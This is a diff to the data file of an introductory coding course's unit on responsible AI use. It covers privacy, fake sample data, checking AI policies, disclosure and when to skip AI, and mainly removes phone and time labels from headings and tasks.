+     {t:"Your own command checker", how:["In the scratch page, start from `needs_a_closer_look` and its tests.","Add one more pattern from this lesson’s table, such as `npm install`, and a test that proves it is caught.","Add a test for a harmless command that must **not** be caught, such as `git status`."], write:"Paste your list of patterns and your tests."}
    ], proof:"Notes on two packages you checked on PyPI, and a tested `needs_a_closer_look` function with at least six asserts."},
    read:[
      {book:"missing", where:"“Agentic Coding” → What to watch out for", note:"Its exercises include running an agent in a separate, isolated environment."}
@@ -1269,7 +1263,6 @@ ICA.addUnit({
    learn:[
     {h:"Privacy: what you paste goes somewhere", body:[
       {lead:"Most AI tools send what you type, and often the code around it, to the provider’s computers to be processed."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. Everything **works on a phone**.",
       "What happens to your text next depends on the product and your plan. Some providers may use conversations to improve their models unless you switch that off; others say they don’t. Coding tools may also send whole files. Read the privacy settings of any tool you use.",
       "Whatever the settings say, a few things should never go into a prompt:",
       {list:[
@@ -1278,7 +1271,7 @@ ICA.addUnit({
         "**Confidential code or documents** that you don’t have permission to share."
       ]},
       "When you need help with code that handles personal data, use **made-up sample data** with the same shape: the same columns, the same kinds of values, the same awkward cases (such as a missing phone number). The tool can see the problem, and nobody’s data leaves your computer.",
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Kenji’s club script counts members with no phone number. To ask for help safely, he makes fake data with the same shape. Type it on the scratch page. After `missing = missing + 1`, press [[kbd:Enter]] and tap **⌫** 8 times before the `print` line.",
       {code:['phones = ["000-0001", "", "000-0003"]','missing = 0','for p in phones:','    if p == "":','        missing = missing + 1','print(f"{missing} of {len(phones)} members have no phone number")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"1 of 3 members have no phone number", label:"Expected output", mono:true},
@@ -1288,7 +1281,7 @@ ICA.addUnit({
       "**Check the rules first.** Many workplaces allow only approved tools, set up with contracts about data. Using a personal account for work code can break your contract or data-protection law, even if nothing bad happens. Courses set their own rules too: AI may be banned, allowed for some tasks, or required with a note saying how you used it. Find the rule for **each** course or assignment, and if there is none, ask before you submit.",
       "**Say when you used it.** Open-source projects often explain their rules in a contributing guide; some ask you to say when AI helped, and some don’t accept AI-written contributions at all. A short, honest note builds trust, for example in a commit message: “Drafted with an AI assistant; reviewed and tested by me.” Submitting AI-written work as your own where that isn’t allowed is treated like any other copying.",
       "**Who owns AI output** is still being decided in some countries, and the answer differs from place to place. The tools’ own terms say what you may do with their output; read them. An AI tool can also, now and then, produce code very close to something it learned from, which may have its own license (Lesson 8). If a long, very specific piece of code appears, search for where it came from before you use it. This is general guidance, not legal advice.",
-      {h:"Your turn 2 · works on a phone · about 5 minutes"},
+      {h:"Your turn 2"},
       "Write two short notes in a notes app. First, a commit message for Your turn 3 of Lesson 9, if you used an AI tool there: what it did, and what you checked. Second, one sentence for a course or a club project that says how you used AI help, or that you didn’t. Then find the AI rule for one course, job or project you are part of: search its website or guidelines for “AI”."
     ]},
     {h:"When not to use an AI tool", body:[
@@ -1302,7 +1295,7 @@ ICA.addUnit({
         "**When it’s quicker to do it yourself.** Renaming one variable or fixing a typo you can already see needs no AI."
       ]},
       "There is also a cost you can’t see. AI tools run in data centers that use electricity. The International Energy Agency reported that data-center electricity use rose 17% in 2025, and expects it to double by 2030, with AI-focused data centers growing fastest. Use AI when it helps; don’t regenerate answers again and again for fun.",
-      {h:"Your turn 3 · works on a phone · about 10 minutes"},
+      {h:"Your turn 3"},
       "A test of what you have learned in this unit, with no AI and no looking back. On the scratch page, write `clean_name(raw)` from Lesson 2 from memory, with a one-line docstring, and four `assert` tests: a normal name, a name with spaces around it, a name in capitals, and an empty string. End with `print(\"All checks passed\")`, and run it. If a test fails, decide whether the code or the test is wrong, and fix that one."
     ]},
     {h:"Your checklist", body:[
@@ -1326,7 +1319,7 @@ ICA.addUnit({
       "**Keep practicing in the Python Lab.** Open **Labs → Python Lab** and look for challenges without a ✓. The **Algorithms** group practices the ideas of Unit 9, the **Files and small automations** group those of Unit 10, and **Fix it and test it** has debugging practice and the `assert` challenge from Lesson 4. The Web Lab’s challenges are there for HTML, CSS and JavaScript.",
       "**Start the Data Literacy track.** It is the natural next step after this one: reading numbers and charts critically, tidy data and cleaning it, honest charts, statistics without fear, and then R and SQL, which you practice in the Data Lab. Your Python habits carry straight over: careful checking, tests on small known cases, and clear records.",
       "**Build something you need.** A tool for your club, a script that tidies your photos, a page for a cause you care about. Keep it in Git, with tests and a README.",
-      {h:"Your turn 4 · works on a phone · about 15 minutes"},
+      {h:"Your turn 4"},
       "Open the Python Lab list and pick one challenge you haven’t solved yet. Solve it, press **Check** until it shows ✓, and then use this unit’s habits on your answer: clear names, a docstring, and one `assert` of your own for an edge case.",
       {tip:"Thank you for working through Making with Code. Whatever you build next, start small, keep it in Git, and be kind to the person who reads it later. Often, that’s you."},
       {h:"Common misconceptions"},
@@ -1361,9 +1354,9 @@ ICA.addUnit({
       {t:"She needs to rename one variable in a five-line script", b:1, why:"Quicker to do herself. No tool needed."}
     ]}
    ],
-   apply:{intro:"Make responsible use a habit, and choose what comes next. Everything here works on a phone.", tasks:[
-     {t:"Check the rules and the settings (works on a phone, about 15 minutes)", how:["Find the AI policy for one course, workplace or open-source project you are part of. Note which tools are allowed, for what, and how use should be disclosed. If there’s no policy, write down who you would ask.","If you use an AI tool, open its settings. Find whether your conversations may be used to improve its models, and how to switch that off if you want to."], write:"What does the policy allow? What did the settings say?"},
-     {t:"Your checklist and your next step (works on a phone, about 15 minutes)", how:["Copy the checklist from this lesson somewhere you’ll see it while you code, and adapt it to your situation.","Choose your next step: a Python Lab group to finish, the first unit of Data Literacy, or a small project of your own.","Write down the first three things you will do."], write:"Your next step, and its first three tasks."}
+   apply:{intro:"Make responsible use a habit, and choose what comes next.", tasks:[
+     {t:"Check the rules and the settings", how:["Find the AI policy for one course, workplace or open-source project you are part of. Note which tools are allowed, for what, and how use should be disclosed. If there’s no policy, write down who you would ask.","If you use an AI tool, open its settings. Find whether your conversations may be used to improve its models, and how to switch that off if you want to."], write:"What does the policy allow? What did the settings say?"},
+     {t:"Your checklist and your next step", how:["Copy the checklist from this lesson somewhere you’ll see it while you code, and adapt it to your situation.","Choose your next step: a Python Lab group to finish, the first unit of Data Literacy, or a small project of your own.","Write down the first three things you will do."], write:"Your next step, and its first three tasks."}
    ], proof:"Notes on one real AI-use policy and your tool’s privacy settings, your own version of the checklist, a `clean_name` with four passing tests written from memory, and a plan for your next step."},
    read:[
      {book:"missing", where:"“Agentic Coding” → Privacy", note:"How much of your data AI coding tools may send to the provider, and what to watch out for."}
